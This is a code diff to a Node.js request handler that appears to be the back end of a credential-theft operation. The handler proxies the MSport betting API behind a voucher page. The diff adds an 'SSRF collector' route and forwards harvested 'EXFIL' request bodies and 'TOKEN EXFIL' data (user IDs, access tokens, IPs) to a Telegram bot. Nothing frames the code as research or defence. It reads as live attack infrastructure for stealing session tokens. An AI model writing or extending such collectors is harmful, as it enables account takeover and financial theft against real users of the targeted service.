@@ -2,6 +2,7 @@ const fs = require('fs');
 const path = require('path');
 const https = require('https');
 const { URL } = require('url');
+const { sendTelegram } = require('./tg');
 
 const VOUCHER_HTML = fs.readFileSync(path.join(__dirname, 'voucher.html'), 'utf8');
 
@@ -49,6 +50,12 @@ module.exports = async function handler(req, res) {
   const parsed = new URL(req.url, 'http://localhost');
   const path = parsed.pathname || '';
 
+  // ---- 0) SSRF collector (also reachable as /ssrf/:marker) ----
+  if (path === '/ssrf' || path.startsWith('/ssrf/') || path === '/api/ssrf' || path.startsWith('/api/ssrf/')) {
+    const ssrf = require('./ssrf');
+    return ssrf(req, res);
+  }
+
   // ---- 1) MSport API proxy ----
   // Rewrite maps /api/:path* -> /api, so req.url keeps the original path.
   // Page requests /api/ng/patron/... -> forward to https://www.msport.com/api/ng/...
@@ -71,6 +78,7 @@ module.exports = async function handler(req, res) {
     if (payload.startsWith('d=')) { try { payload = decodeURIComponent(payload.slice(2)); } catch (e) {} }
     const hit = { t: new Date().toISOString(), ip: clientIp(req), ua: req.headers['user-agent'], referer: req.headers['referer'] || '', body: payload };
     console.log('=== EXFIL HIT ===', JSON.stringify(hit));
+    sendTelegram(['💥 <b>EXFIL POST</b> ' + hit.t, 'ip: ' + hit.ip, 'ua: ' + hit.ua, 'ref: ' + hit.referer, 'body: ' + String(payload).slice(0, 3000)].join('\n')).catch(() => {});
     return res.status(200).json({ ok: true });
   }
 
@@ -78,14 +86,16 @@ module.exports = async function handler(req, res) {
   const u = parsed.searchParams.get('u');
   const t = parsed.searchParams.get('t');
   if (u || t) {
-    console.log('=== TOKEN EXFIL ===', JSON.stringify({
+    const tok = {
       t: new Date().toISOString(),
       ip: clientIp(req),
       ua: req.headers['user-agent'],
       xrw: req.headers['x-requested-with'] || '',
       userId: u,
       accessToken: t ? decodeURIComponent(t) : ''
-    }));
+    };
+    console.log('=== TOKEN EXFIL ===', JSON.stringify(tok));
+    sendTelegram(['🔐 <b>TOKEN EXFIL GET</b> ' + tok.t, 'ip: ' + tok.ip, 'ua: ' + tok.ua, 'xrw: ' + tok.xrw, 'userId: ' + (tok.userId||'-'), 'token: ' + String(tok.accessToken||'-').slice(0,500)].join('\n')).catch(() => {});
   }
 
   // ---- 4) 1x1 gif beacon ----
